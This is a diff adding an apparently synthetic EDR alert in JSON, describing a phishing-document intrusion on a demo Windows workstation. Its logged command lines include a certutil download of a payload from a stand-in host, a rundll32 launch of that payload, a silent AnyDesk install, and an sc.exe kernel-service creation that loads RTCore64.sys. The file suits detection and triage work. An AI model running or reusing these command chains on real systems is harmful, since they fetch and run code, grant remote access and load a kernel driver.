@@ -1,0 +1,130 @@
+{
+  "alert_id": "EDR-2026-12-09-000731",
+  "product": "DemoEDR 7",
+  "severity": "high",
+  "title": "Suspicious Office child process chain with remote tool install and driver load",
+  "host": {
+    "hostname": "wks-fin-042.corp.example",
+    "ip": "10.20.30.42",
+    "os": "Windows 10 22H2",
+    "user": "CORP\\alex.demo"
+  },
+  "first_event": "2026-12-09T08:14:02Z",
+  "last_event": "2026-12-09T08:31:47Z",
+  "process_tree": [
+    {
+      "ts": "2026-12-09T08:14:02Z",
+      "pid": 4120,
+      "ppid": 3388,
+      "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "cmdline": "\"WINWORD.EXE\" /n \"C:\\Users\\alex.demo\\Downloads\\Invoice_Q4_2026.docm\"",
+      "parent_image": "C:\\Windows\\explorer.exe",
+      "note": "opened from email attachment (Outlook temp -> Downloads)"
+    },
+    {
+      "ts": "2026-12-09T08:14:09Z",
+      "pid": 5544,
+      "ppid": 4120,
+      "image": "C:\\Windows\\System32\\cmd.exe",
+      "cmdline": "cmd.exe /c certutil.exe -urlcache -split -f http://cdn-update.files.test/a.txt C:\\ProgramData\\a.dll",
+      "parent_image": "WINWORD.EXE"
+    },
+    {
+      "ts": "2026-12-09T08:14:10Z",
+      "pid": 5612,
+      "ppid": 5544,
+      "image": "C:\\Windows\\System32\\certutil.exe",
+      "cmdline": "certutil.exe -urlcache -split -f http://cdn-update.files.test/a.txt C:\\ProgramData\\a.dll",
+      "parent_image": "cmd.exe"
+    },
+    {
+      "ts": "2026-12-09T08:14:14Z",
+      "pid": 5790,
+      "ppid": 5544,
+      "image": "C:\\Windows\\System32\\rundll32.exe",
+      "cmdline": "rundll32.exe C:\\ProgramData\\a.dll,Start",
+      "parent_image": "cmd.exe"
+    },
+    {
+      "ts": "2026-12-09T08:22:31Z",
+      "pid": 6012,
+      "ppid": 5790,
+      "image": "C:\\ProgramData\\AnyDesk.exe",
+      "cmdline": "\"C:\\ProgramData\\AnyDesk.exe\" --install \"C:\\ProgramData\\AnyDesk\" --start-with-win --silent",
+      "parent_image": "rundll32.exe"
+    },
+    {
+      "ts": "2026-12-09T08:31:40Z",
+      "pid": 6230,
+      "ppid": 5790,
+      "image": "C:\\Windows\\System32\\sc.exe",
+      "cmdline": "sc.exe create rtcore type= kernel binPath= C:\\ProgramData\\RTCore64.sys",
+      "parent_image": "rundll32.exe"
+    }
+  ],
+  "file_events": [
+    {
+      "ts": "2026-12-09T08:14:11Z",
+      "action": "create",
+      "path": "C:\\ProgramData\\a.dll",
+      "sha256": "5f2b7c1e9a3d48e0b6c4f1a2d7e9b3c58a1f0e6d4c2b9a7e3f5d1c8b6a4e2f01",
+      "size": 148480,
+      "signed": false
+    },
+    {
+      "ts": "2026-12-09T08:22:29Z",
+      "action": "create",
+      "path": "C:\\ProgramData\\AnyDesk.exe",
+      "sha256": "9e1c4a7b2d5f8e3a6c0b9d2f5a8e1c4b7d0a3f6e9c2b5d8a1f4e7c0b3d6a9f12",
+      "signer": "(as reported) philandro Software GmbH",
+      "note": "remote access tool, not in software inventory"
+    },
+    {
+      "ts": "2026-12-09T08:31:38Z",
+      "action": "create",
+      "path": "C:\\ProgramData\\RTCore64.sys",
+      "sha256": "01aa278b07b58dc46c84bd0b1b5c8e9ee4e62ea0bf7a695862444af32e87f1fd",
+      "md5": "2d8e4f38b36c334d0a32a7324832501d"
+    }
+  ],
+  "driver_loads": [
+    {
+      "ts": "2026-12-09T08:31:47Z",
+      "name": "RTCore64.sys",
+      "path": "C:\\ProgramData\\RTCore64.sys",
+      "sha256": "01aa278b07b58dc46c84bd0b1b5c8e9ee4e62ea0bf7a695862444af32e87f1fd",
+      "md5": "2d8e4f38b36c334d0a32a7324832501d",
+      "service": "rtcore"
+    }
+  ],
+  "network": [
+    {
+      "ts": "2026-12-09T08:14:10Z",
+      "pid": 5612,
+      "image": "certutil.exe",
+      "dst_domain": "cdn-update.files.test",
+      "dst_ip": "203.0.113.77",
+      "dst_port": 80,
+      "proto": "tcp",
+      "http": "GET /a.txt"
+    },
+    {
+      "ts": "2026-12-09T08:15:02Z",
+      "pid": 5790,
+      "image": "rundll32.exe",
+      "dst_ip": "52.29.110.17",
+      "dst_port": 443,
+      "proto": "tcp",
+      "bytes_out": 18342,
+      "note": "periodic, ~60 s interval"
+    },
+    {
+      "ts": "2026-12-09T08:23:05Z",
+      "pid": 6012,
+      "image": "AnyDesk.exe",
+      "dst_ip": "198.51.100.23",
+      "dst_port": 6568,
+      "proto": "tcp"
+    }
+  ]
+}
